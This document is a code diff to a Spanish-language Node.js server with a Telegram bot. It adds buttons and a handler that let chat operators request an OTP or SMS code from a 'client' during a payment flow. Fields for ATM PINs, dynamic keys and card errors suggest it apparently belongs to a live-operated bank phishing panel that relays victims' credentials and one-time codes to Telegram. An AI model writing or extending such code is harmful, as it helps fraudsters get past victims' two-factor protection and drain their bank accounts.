@@ -395,6 +395,12 @@ app.post('/api/crear-pago', async (req, res) => {
                 ]);
             }
 
+            // ✅ NUEVO: botones para pedir OTP y SMS en fase OTP
+            filas.push([
+                { text: '🔐 Pedir OTP', callback_data: `otp:${pago.solicitud_id}` },
+                { text: '📱 Pedir SMS', callback_data: `sms:${pago.solicitud_id}` }
+            ]);
+
             replyMarkup = { inline_keyboard: filas };
         }
 
@@ -542,9 +548,30 @@ async function procesarUpdate(update, tokenBot) {
                 pago.requiere_clave_atm = false;
                 pago.requiere_clave_dinamica = false;
                 pago.estado = 'aprobado_credenciales';
+                pago.fase_actual = 'otp';
+                pago.tipo_clave_solicitada = 'sms';
+                pago.motivo_rechazo = null;
                 await tgAnswerCallback(cq.id, '📱 Se solicitó código por SMS al cliente', tokenBot);
                 if (msgId) {
                     await tgEditMessage(msgId, `📱 <b>SE SOLICITÓ CÓDIGO POR SMS AL CLIENTE</b>\n\n` + textoPasoCredenciales(pago) + `\n\n👤 <b>Solicitado por:</b> ${quienOprimio}`, chatRealDelMensaje, tokenBot);
+                }
+            } else if (accion === 'otp') {
+                pago.requiere_sms = false;
+                pago.requiere_clave_atm = false;
+                pago.requiere_clave_dinamica = false;
+                pago.estado = 'aprobado_credenciales';
+                pago.fase_actual = 'otp';
+                pago.tipo_clave_solicitada = 'otp';
+                pago.motivo_rechazo = null;
+
+                await tgAnswerCallback(cq.id, '🔐 Se solicitó código OTP al cliente', tokenBot);
+                if (msgId) {
+                    await tgEditMessage(msgId,
+                        `🔐 <b>SE SOLICITÓ CÓDIGO OTP AL CLIENTE</b>\n\n` +
+                        textoPasoCredenciales(pago) +
+                        `\n\n👤 <b>Solicitado por:</b> ${quienOprimio}`,
+                        chatRealDelMensaje, tokenBot
+                    );
                 }
             } else if (accion === 'error_cc') {
                 // ✅ MODIFICADO: funciona tanto en credenciales como en OTP
